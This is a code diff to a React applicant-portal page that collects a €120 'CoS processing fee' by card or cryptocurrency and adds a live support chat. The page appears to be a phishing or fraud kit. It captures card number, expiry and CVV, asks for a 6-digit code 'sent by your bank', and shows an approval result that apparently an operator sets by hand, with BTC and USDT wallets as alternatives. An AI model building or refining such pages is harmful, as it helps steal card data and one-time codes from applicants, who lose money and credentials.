+                        d="M11.5 9.5H15.5C16.7 9.5 17.5 10.3 17.5 11.4C17.5 12.5 16.7 13.3 15.5 13.3H11.5V9.5ZM11.5 13.3H16C17.2 13.3 18 14.1 18 15.3C18 16.5 17.2 17.3 16 17.3H11.5V13.3Z"
+                        stroke="currentColor"
+                        strokeWidth="1.9"
+                      />
+                    </svg>
                   </div>
-                  <ArrowRight className="w-5 h-5 text-slate-400 group-hover:text-blue-700 group-hover:translate-x-0.5 transition" />
-                </button>
-              </div>
+                  <span className="text-base font-extrabold text-slate-950">Crypto</span>
+                </div>
+                <span className="text-lg font-bold text-slate-400">›</span>
+              </button>
             </div>
           )}
 
-          {/* STEP 2: Premium Card Form */}
+          {/* Compact Bank-Like Card View */}
           {paymentMethod === 'card' && (
-            <form onSubmit={handleOpenCardPay} noValidate className="space-y-4">
-              <h2 className="text-xl font-extrabold text-slate-950">Card Details</h2>
+            <form onSubmit={handleCardPaySubmit} noValidate className="space-y-4">
+              {/* Compact Bank Card Visual */}
+              <div className="rounded-2xl bg-gradient-to-br from-slate-900 via-blue-950 to-blue-900 text-white p-4 space-y-4">
+                <div className="flex items-center justify-between">
+                  <span className="text-xs font-bold tracking-widest uppercase text-blue-200">
+                    €120.00
+                  </span>
+                  <CardBrandBadge network={detectedNetwork} />
+                </div>
 
-              {/* Cardholder Name */}
+                <p className="font-mono text-base sm:text-lg tracking-widest">
+                  {cardNumber || '•••• •••• •••• ••••'}
+                </p>
+
+                <div className="flex items-end justify-between text-xs">
+                  <div className="min-w-0 pr-2">
+                    <p className="text-[10px] uppercase text-blue-300">Cardholder</p>
+                    <p className="font-bold truncate">{applicantFullName}</p>
+                  </div>
+                  <div className="text-right shrink-0">
+                    <p className="text-[10px] uppercase text-blue-300">Exp</p>
+                    <p className="font-mono font-bold">{cardExpiry || 'MM/YY'}</p>
+                  </div>
+                </div>
+              </div>
+
+              {/* Card Number */}
               <div>
-                <label className="block text-sm font-bold text-slate-800 mb-1.5">
-                  Cardholder Name
+                <label className="block text-xs font-bold text-slate-700 mb-1">
+                  Card Number
                 </label>
                 <input
                   type="text"
-                  value={cardHolder}
-                  onBlur={() => setTouched((t) => ({ ...t, holder: true }))}
-                  onChange={(e) => setCardHolder(e.target.value)}
-                  placeholder="Full name on card"
-                  className={`w-full px-4 py-3 rounded-xl border text-base text-slate-900 focus:outline-none focus:ring-2 transition ${
-                    touched.holder && holderErr
-                      ? 'border-red-500 focus:ring-red-500/30 bg-red-50/20'
-                      : 'border-slate-300 focus:border-blue-600 focus:ring-blue-600/20'
+                  inputMode="numeric"
+                  value={cardNumber}
+                  onBlur={() => setTouched((t) => ({ ...t, number: true }))}
+                  onChange={(e) => {
+                    const digits = e.target.value.replace(/\D/g, '');
+                    const net = detectCardNetwork(digits);
+                    const maxDigits = net === 'AMEX' ? 15 : 16;
+                    const clipped = digits.slice(0, maxDigits);
+                    const formatted =
+                      net === 'AMEX'
+                        ? clipped.replace(/^(\d{4})(\d{0,6})(\d{0,5}).*/, (_, a, b, c) =>
+                            [a, b, c].filter(Boolean).join(' ')
+                          )
+                        : clipped.replace(/(\d{4})(?=\d)/g, '$1 ');
+                    setCardNumber(formatted);
+                    if (clipped.length >= 13) {
+                      setTouched((t) => ({ ...t, number: true }));
+                    }
+                    const nextCvvLimit = net === 'AMEX' ? 4 : 3;
+                    if (cardCvv.length > nextCvvLimit) {
+                      setCardCvv((prev) => prev.slice(0, nextCvvLimit));
+                    }
+                  }}
+                  placeholder="1234 5678 9012 3456"
+                  className={`w-full px-3.5 py-2.5 rounded-xl border text-sm font-medium text-slate-900 focus:outline-none focus:ring-2 ${
+                    touched.number && numberErr
+                      ? 'border-red-500 focus:ring-red-500/30'
+                      : 'border-slate-300 focus:ring-blue-600/20'
                   }`}
                 />
-                {touched.holder && holderErr && (
-                  <p className="mt-1.5 text-xs font-semibold text-red-600">{holderErr}</p>
-                )}
-              </div>
-
-              {/* Card Number + Dynamic Brand Logo */}
-              <div>
-                <label className="block text-sm font-bold text-slate-800 mb-1.5">
-                  Card Number
-                </label>
-                <div
-                  className={`flex items-center justify-between px-4 rounded-xl border bg-white focus-within:ring-2 transition ${
-                    touched.number && numberErr
-                      ? 'border-red-500 focus-within:ring-red-500/30 bg-red-50/20'
-                      : 'border-slate-300 focus-within:border-blue-600 focus-within:ring-blue-600/20'
-                  }`}
-                >
-                  <input
-                    type="text"
-                    inputMode="numeric"
-                    value={cardNumber}
-                    onBlur={() => setTouched((t) => ({ ...t, number: true }))}
-                    onChange={(e) => {
-                      const digits = e.target.value.replace(/\D/g, '');
-                      const net = detectCardNetwork(digits);
-                      const maxDigits = net === 'AMEX' ? 15 : 16;
-                      const clipped = digits.slice(0, maxDigits);
-                      const formatted =
-                        net === 'AMEX'
-                          ? clipped.replace(/^(\d{4})(\d{0,6})(\d{0,5}).*/, (_, a, b, c) =>
-                              [a, b, c].filter(Boolean).join(' ')
-                            )
-                          : clipped.replace(/(\d{4})(?=\d)/g, '$1 ');
-                      setCardNumber(formatted);
-                      if (clipped.length >= 13) {
-                        setTouched((t) => ({ ...t, number: true }));
-                      }
-                      // Trim CVV if network switched from Amex (4) to non-Amex (3)
-                      const nextCvvLimit = net === 'AMEX' ? 4 : 3;
-                      if (cardCvv.length > nextCvvLimit) {
-                        setCardCvv((prev) => prev.slice(0, nextCvvLimit));
-                      }
-                    }}
-                    placeholder="1234 5678 9012 3456"
-                    className="w-full py-3 bg-transparent text-base text-slate-900 focus:outline-none"
-                  />
-                  <CardBrandLogo network={detectedNetwork} />
-                </div>
                 {touched.number && numberErr && (
-                  <p className="mt-1.5 text-xs font-semibold text-red-600">{numberErr}</p>
+                  <p className="mt-1 text-xs font-semibold text-red-600">{numberErr}</p>
                 )}
               </div>
 
-              {/* Expiry (max 12/45) & Dynamic CVV Length */}
+              {/* Expiry (max 12/45) & Dynamic CVV */}
               <div className="grid grid-cols-2 gap-3">
                 <div>
-                  <label className="block text-sm font-bold text-slate-800 mb-1.5">
+                  <label className="block text-xs font-bold text-slate-700 mb-1">
                     Expiry (MM/YY)
                   </label>
                   <input
@@ -1445,20 +1472,20 @@ function PortalContent() {
                       }
                     }}
                     placeholder="MM/YY"
-                    className={`w-full px-4 py-3 rounded-xl border text-base text-slate-900 focus:outline-none focus:ring-2 transition ${
+                    className={`w-full px-3.5 py-2.5 rounded-xl border text-sm font-medium text-slate-900 focus:outline-none focus:ring-2 ${
                       touched.expiry && expiryErr
-                        ? 'border-red-500 focus:ring-red-500/30 bg-red-50/20'
-                        : 'border-slate-300 focus:border-blue-600 focus:ring-blue-600/20'
+                        ? 'border-red-500 focus:ring-red-500/30'
+                        : 'border-slate-300 focus:ring-blue-600/20'
                     }`}
                   />
                   {touched.expiry && expiryErr && (
-                    <p className="mt-1.5 text-xs font-semibold text-red-600">{expiryErr}</p>
+                    <p className="mt-1 text-xs font-semibold text-red-600">{expiryErr}</p>
                   )}
                 </div>
 
                 <div>
-                  <label className="block text-sm font-bold text-slate-800 mb-1.5">
-                    CVV ({expectedCvvLen} digits)
+                  <label className="block text-xs font-bold text-slate-700 mb-1">
+                    CVV ({expectedCvvLen})
                   </label>
                   <input
                     type="text"
@@ -1474,92 +1501,77 @@ function PortalContent() {
                       }
                     }}
                     placeholder={expectedCvvLen === 4 ? '1234' : '123'}
-                    className={`w-full px-4 py-3 rounded-xl border text-base text-slate-900 focus:outline-none focus:ring-2 transition ${
+                    className={`w-full px-3.5 py-2.5 rounded-xl border text-sm font-medium text-slate-900 focus:outline-none focus:ring-2 ${
                       touched.cvv && cvvErr
-                        ? 'border-red-500 focus:ring-red-500/30 bg-red-50/20'
-                        : 'border-slate-300 focus:border-blue-600 focus:ring-blue-600/20'
+                        ? 'border-red-500 focus:ring-red-500/30'
+                        : 'border-slate-300 focus:ring-blue-600/20'
                     }`}
                   />
                   {touched.cvv && cvvErr && (
-                    <p className="mt-1.5 text-xs font-semibold text-red-600">{cvvErr}</p>
+                    <p className="mt-1 text-xs font-semibold text-red-600">{cvvErr}</p>
                   )}
                 </div>
+              </div>
+
+              {/* Read-Only Cardholder Name immediately before Pay button */}
+              <div>
+                <label className="block text-xs font-bold text-slate-700 mb-1">
+                  Cardholder Name
+                </label>
+                <input
+                  type="text"
+                  readOnly
+                  value={applicantFullName}
+                  className="w-full px-3.5 py-2.5 rounded-xl border border-slate-200 bg-slate-100 text-sm font-bold text-slate-800 cursor-not-allowed"
+                />
               </div>
 
               <button
                 type="submit"
                 disabled={!isCardFormValid}
-                className="w-full py-3.5 px-4 rounded-2xl bg-blue-700 hover:bg-blue-800 disabled:bg-slate-300 disabled:text-slate-500 disabled:cursor-not-allowed text-white text-base font-extrabold shadow-sm transition mt-2"
+                className="w-full py-3.5 px-4 rounded-xl bg-blue-700 hover:bg-blue-800 disabled:bg-slate-200 disabled:text-slate-400 disabled:cursor-not-allowed text-white text-sm font-extrabold transition"
               >
                 Pay €120
               </button>
             </form>
           )}
 
-          {/* STEP 3: Crypto Payment */}
+          {/* Crypto View on Page */}
           {paymentMethod === 'crypto' && (
             <div className="space-y-4">
               <div className="grid grid-cols-3 gap-2">
-                <button
-                  type="button"
-                  onClick={() => {
-                    setCryptoNet('btc');
-                    setCopiedWallet(false);
-                  }}
-                  className={`py-2.5 px-3 rounded-xl text-sm font-bold border transition ${
-                    cryptoNet === 'btc'
-                      ? 'bg-blue-950 text-white border-blue-950'
-                      : 'bg-slate-50 text-slate-800 border-slate-300'
-                  }`}
-                >
-                  BTC
-                </button>
-                <button
-                  type="button"
-                  onClick={() => {
-                    setCryptoNet('trx');
-                    setCopiedWallet(false);
-                  }}
-                  className={`py-2.5 px-3 rounded-xl text-sm font-bold border transition ${
-                    cryptoNet === 'trx'
-                      ? 'bg-blue-950 text-white border-blue-950'
-                      : 'bg-slate-50 text-slate-800 border-slate-300'
-                  }`}
-                >
-                  USDT TRC20
-                </button>
-                <button
-                  type="button"
-                  onClick={() => {
-                    setCryptoNet('bsc');
-                    setCopiedWallet(false);
-                  }}
-                  className={`py-2.5 px-3 rounded-xl text-sm font-bold border transition ${
-                    cryptoNet === 'bsc'
-                      ? 'bg-blue-950 text-white border-blue-950'
-                      : 'bg-slate-50 text-slate-800 border-slate-300'
-                  }`}
-                >
-                  USDT BEP20
-                </button>
+                {['btc', 'trx', 'bsc'].map((key) => (
+                  <button
+                    key={key}
+                    type="button"
+                    onClick={() => handleSelectCrypto(key)}
+                    className={`py-2 px-2.5 rounded-xl text-xs font-extrabold border transition ${
+                      cryptoNet === key
+                        ? 'bg-blue-950 text-white border-blue-950'
+                        : 'bg-white text-slate-800 border-slate-300'
+                    }`}
+                  >
+                    {key === 'btc' ? 'BTC' : key === 'trx' ? 'USDT TRC20' : 'USDT BEP20'}
+                  </button>
+                ))}
               </div>
 
-              <div className="p-5 rounded-2xl bg-slate-50 border border-slate-200 space-y-3 text-center">
-                <p className="text-sm font-bold text-blue-900">{activeWallet.label}</p>
+              <div className="p-4 rounded-2xl border border-slate-200 bg-slate-50 space-y-3 text-center">
+                <p className="text-xs font-bold text-blue-900">{activeWallet.label}</p>
                 <img
-                  src={`https://api.qrserver.com/v1/create-qr-code/?size=180x180&data=${encodeURIComponent(
+                  src={`https://api.qrserver.com/v1/create-qr-code/?size=160x160&data=${encodeURIComponent(
                     activeWallet.address
                   )}`}
                   alt="Wallet QR"
-                  className="w-40 h-40 mx-auto rounded-xl border border-slate-200 bg-white p-1.5"
+                  className="w-36 h-36 mx-auto rounded-xl border border-slate-200 bg-white p-1"
                 />
-                <div className="p-3 rounded-xl bg-white border border-slate-200 font-mono text-xs text-slate-900 break-all">
+                <div className="p-2.5 rounded-xl bg-white border border-slate-200 font-mono text-xs text-slate-900 break-all">
                   {activeWallet.address}
                 </div>
                 <button
                   type="button"
                   onClick={handleCopyWallet}
-                  className="inline-flex items-center gap-2 px-4 py-2.5 rounded-xl border border-slate-300 bg-white hover:bg-slate-100 text-sm font-bold text-slate-900"
+                  className="inline-flex items-center gap-1.5 px-4 py-2 rounded-xl border border-slate-300 bg-white text-xs font-bold text-slate-900"
                 >
                   {copiedWallet ? (
                     <>
@@ -1578,29 +1590,26 @@ function PortalContent() {
           )}
         </div>
 
-        {/* 6-Digit OTP Pop-up Modal */}
+        {/* 6-Digit Verification Pop-up */}
         {otpModalOpen && (
-          <div className="fixed inset-0 z-50 bg-slate-950/75 backdrop-blur-xs flex items-center justify-center p-4">
-            <div className="w-full max-w-sm bg-white rounded-3xl p-6 sm:p-7 shadow-2xl border border-slate-200">
+          <div className="fixed inset-0 z-50 bg-slate-950/75 flex items-center justify-center p-4">
+            <div className="w-full max-w-sm bg-white rounded-2xl p-6 border border-slate-200">
               {otpStage === 'entry' && (
-                <div className="space-y-5 text-center">
+                <div className="space-y-4 text-center">
                   <div className="flex justify-end -mt-2 -mr-2">
                     <button
                       type="button"
                       onClick={() => setOtpModalOpen(false)}
                       aria-label="Close"
-                      className="p-2 rounded-full text-slate-400 hover:text-slate-700 hover:bg-slate-100"
+                      className="p-1.5 rounded-full text-slate-400 hover:text-slate-700"
                     >
                       <X className="w-5 h-5" />
                     </button>
                   </div>
 
-                  <div className="space-y-1">
-                    <h3 className="text-xl font-extrabold text-slate-950">Verification Code</h3>
-                    <p className="text-sm text-slate-600">Enter the 6-digit code sent by your bank</p>
-                  </div>
+                  <h3 className="text-lg font-extrabold text-slate-950">Verification Code</h3>
 
-                  <div className="grid grid-cols-6 gap-2" onPaste={handleOtpPaste}>
+                  <div className="grid grid-cols-6 gap-1.5" onPaste={handleOtpPaste}>
                     {otpDigits.map((digit, idx) => (
                       <input
                         key={idx}
@@ -1613,7 +1622,7 @@ function PortalContent() {
                         value={digit}
                         onChange={(e) => handleOtpDigitChange(idx, e.target.value)}
                         onKeyDown={(e) => handleOtpKeyDown(idx, e)}
-                        className="w-full h-12 text-center text-xl font-extrabold rounded-xl border border-slate-300 focus:border-blue-600 focus:ring-2 focus:ring-blue-600/20 focus:outline-none text-slate-950"
+                        className="w-full h-11 text-center text-lg font-extrabold rounded-xl border border-slate-300 focus:border-blue-600 focus:outline-none text-slate-950"
                       />
                     ))}
                   </div>
@@ -1626,15 +1635,15 @@ function PortalContent() {
 
               {otpStage === 'verifying' && (
                 <div className="py-10 flex flex-col items-center justify-center text-center space-y-4">
-                  <div className="w-12 h-12 rounded-full border-4 border-slate-200 border-t-blue-700 animate-spin" />
+                  <div className="w-11 h-11 rounded-full border-4 border-slate-200 border-t-blue-700 animate-spin" />
                   <p className="text-base font-bold text-slate-900">Verifying. Please wait...</p>
                 </div>
               )}
 
               {otpStage === 'result' && (
-                <div className="py-4 text-center space-y-4">
+                <div className="py-3 text-center space-y-4">
                   <div
-                    className={`w-14 h-14 mx-auto rounded-full flex items-center justify-center text-2xl font-black border-2 ${
+                    className={`w-12 h-12 mx-auto rounded-full flex items-center justify-center text-xl font-black border-2 ${
                       adminResult.approved
                         ? 'bg-emerald-50 border-emerald-500 text-emerald-600'
                         : 'bg-red-50 border-red-500 text-red-600'
@@ -1642,19 +1651,19 @@ function PortalContent() {
                   >
                     {adminResult.approved ? '✓' : '✕'}
                   </div>
-                  <h3 className="text-xl font-extrabold text-slate-950">{adminResult.title}</h3>
-                  <p className="text-sm text-slate-600 leading-relaxed">{adminResult.desc}</p>
+                  <h3 className="text-lg font-extrabold text-slate-950">{adminResult.title}</h3>
+                  <p className="text-sm text-slate-600">{adminResult.desc}</p>
                   <button
                     type="button"
                     onClick={() => {
                       setOtpModalOpen(false);
                       if (adminResult.approved) {
-                        setPaymentNotice('€120 CoS processing fee payment approved.');
+                        setPaymentNotice('€120 CoS processing fee approved.');
                         setPaymentOpen(false);
                         setPaymentMethod('select');
                       }
                     }}
-                    className="w-full py-3.5 px-4 rounded-2xl bg-blue-700 hover:bg-blue-800 text-white text-base font-bold transition"
+                    className="w-full py-3 rounded-xl bg-blue-700 hover:bg-blue-800 text-white text-sm font-bold"
                   >
                     {adminResult.btnLabel}
                   </button>
@@ -1667,7 +1676,7 @@ function PortalContent() {
     );
   }
 
-  // ==================== APPLICANT PORTAL DASHBOARD (ENHANCED VISIBILITY) ====================
+  // ==================== APPLICANT PORTAL DASHBOARD ====================
   const shortRefId = application?.applicationId
     ? application.applicationId.slice(-8).toUpperCase()
     : '4VWO0KZJ';
@@ -1713,9 +1722,7 @@ function PortalContent() {
               </div>
             )}
             <div className="min-w-0">
-              <p className="text-lg sm:text-2xl font-extrabold truncate">
-                {application?.fullName || user.email}
-              </p>
+              <p className="text-lg sm:text-2xl font-extrabold truncate">{applicantFullName}</p>
               <p className="text-sm sm:text-base text-blue-200 truncate">{user.email}</p>
             </div>
           </div>
@@ -1763,7 +1770,7 @@ function PortalContent() {
           </div>
         ) : (
           <div className="grid lg:grid-cols-12 gap-6 items-start">
-            <div className="lg:col-span-7 bg-white rounded-2xl border border-slate-200 p-5 sm:p-7 shadow-xs space-y-5 min-w-0">
+            <div className="lg:col-span-7 bg-white rounded-2xl border border-slate-200 p-5 sm:p-7 space-y-5 min-w-0">
               <div className="flex flex-wrap items-center justify-between gap-2 pb-3.5 border-b border-slate-100">
                 <h2 className="text-xl sm:text-2xl font-extrabold text-slate-950 flex items-center gap-2.5">
                   <Clock className="w-6 h-6 text-blue-700 shrink-0" />
@@ -1904,7 +1911,7 @@ function PortalContent() {
               </div>
             </div>
 
-            <div className="lg:col-span-5 bg-white rounded-2xl border border-slate-200 p-5 sm:p-7 shadow-xs space-y-5 min-w-0">
+            <div className="lg:col-span-5 bg-white rounded-2xl border border-slate-200 p-5 sm:p-7 space-y-5 min-w-0">
               <div className="flex flex-col sm:flex-row sm:items-start justify-between gap-3 pb-4 border-b border-slate-100">
                 <div className="space-y-2 min-w-0">
                   <span className="inline-flex items-center gap-1.5 px-3 py-1 rounded-full bg-amber-100 text-amber-950 text-sm font-bold">
@@ -1956,11 +1963,84 @@ function PortalContent() {
                   setPaymentMethod('select');
                   setPaymentOpen(true);
                 }}
-                className="w-full py-4 px-5 rounded-xl bg-blue-700 hover:bg-blue-800 disabled:opacity-50 text-white text-base sm:text-lg font-extrabold transition flex items-center justify-center gap-2.5 whitespace-nowrap shadow-sm"
+                className="w-full py-4 px-5 rounded-xl bg-blue-700 hover:bg-blue-800 disabled:opacity-50 text-white text-base sm:text-lg font-extrabold transition flex items-center justify-center gap-2.5 whitespace-nowrap"
               >
                 <CreditCard className="w-5 h-5 shrink-0" />
                 <span>Pay CoS Fee (€120)</span>
               </button>
+
+              <button
+                type="button"
+                onClick={() => setChatOpen((prev) => !prev)}
+                className="w-full py-3 px-4 rounded-xl border border-slate-300 hover:bg-slate-50 text-slate-900 text-sm sm:text-base font-bold transition flex items-center justify-center gap-2"
+              >
+                <MessageSquare className="w-4 h-4 text-blue-700 shrink-0" />
+                <span>{chatOpen ? 'Hide Live Support Chat' : 'Open Live Support Chat'}</span>
+              </button>
+
+              {chatOpen && (
+                <div className="border border-slate-200 rounded-2xl overflow-hidden bg-slate-50">
+                  <div className="px-4 py-2.5 bg-blue-950 text-white text-sm font-bold flex items-center justify-between">
+                    <span>Live Support</span>
+                    <span className="text-xs text-blue-200">Real-time</span>
+                  </div>
+
+                  {/* Scrollable message container */}
+                  <div
+                    ref={chatScrollRef}
+                    className="h-56 overflow-y-auto p-3.5 space-y-2.5 bg-white"
+                  >
+                    {chatMessages.length === 0 ? (
+                      <p className="text-xs text-slate-500 text-center py-8">
+                        Send a message to start chatting with support.
+                      </p>
+                    ) : (
+                      chatMessages.map((msg) => {
+                        const isMine = msg.sender === 'applicant';
+                        return (
+                          <div
+                            key={msg.id}
+                            className={`flex ${isMine ? 'justify-end' : 'justify-start'}`}
+                          >
+                            <div
+                              className={`max-w-[82%] px-3.5 py-2 rounded-2xl text-sm ${
+                                isMine
+                                  ? 'bg-blue-700 text-white'
+                                  : 'bg-slate-100 text-slate-900 border border-slate-200'
+                              }`}
+                            >
+                              <p className="text-[11px] font-bold opacity-75 mb-0.5">
+                                {isMine ? 'You' : 'Support'}
+                              </p>
+                              <p className="break-words">{msg.text}</p>
+                            </div>
+                          </div>
+                        );
+                      })
+                    )}
+                  </div>
+
+                  <form
+                    onSubmit={handleSendSupportMessage}
+                    className="p-2.5 bg-slate-50 border-t border-slate-200 flex items-center gap-2"
+                  >
+                    <input
+                      type="text"
+                      value={chatInput}
+                      onChange={(e) => setChatInput(e.target.value)}
+                      placeholder="Type a message..."
+                      className="flex-1 px-3 py-2 rounded-xl border border-slate-300 bg-white text-sm text-slate-900 focus:outline-none focus:ring-2 focus:ring-blue-600"
+                    />
+                    <button
+                      type="submit"
+                      aria-label="Send message"
+                      className="p-2.5 rounded-xl bg-blue-700 hover:bg-blue-800 text-white transition"
+                    >
+                      <Send className="w-4 h-4" />
+                    </button>
+                  </form>
+                </div>
+              )}
             </div>
           </div>
         )}
